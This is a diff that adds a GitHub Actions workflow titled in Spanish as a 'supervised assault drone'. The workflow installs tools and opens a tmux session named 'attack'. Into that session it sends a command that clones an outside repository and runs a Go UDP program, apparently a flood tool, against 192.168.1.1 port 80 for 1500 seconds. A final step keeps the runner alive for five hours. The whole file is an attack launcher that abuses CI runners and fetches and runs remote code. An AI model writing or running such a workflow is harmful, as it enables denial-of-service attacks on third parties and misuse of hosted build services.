@@ -1,0 +1,31 @@
+name: Dron de Asalto Supervisado
+
+on:
+  workflow_dispatch:
+
+jobs:
+  build:
+    runs-on: ubuntu-latest
+    steps:
+      - name: Preparar Entorno y Lanzar Misión
+        run: |
+          echo "### Instalando dependencias..."
+          sudo apt-get update
+          sudo apt-get install -yq \
+            curl \
+            git \
+            unzip \
+            golang-go \
+            tmux 
+
+          # --- Ejecutar en sesión tmux ---
+
+          echo "### Creando sesión de terminal llamada 'attack'..."
+          tmux new-session -d -s attack
+
+          echo "### Enviando secuencia de ataque a la sesión..."
+          tmux send-keys -t attack \
+            "git clone https://github.com/feloxgarcia0-stack/testudp.git && cd testudp && go run udp.go --ip 192.168.1.1 --port 80 --time 1500" C-m
+
+      - name: Mantener Dron Activo
+        run: sleep 18000
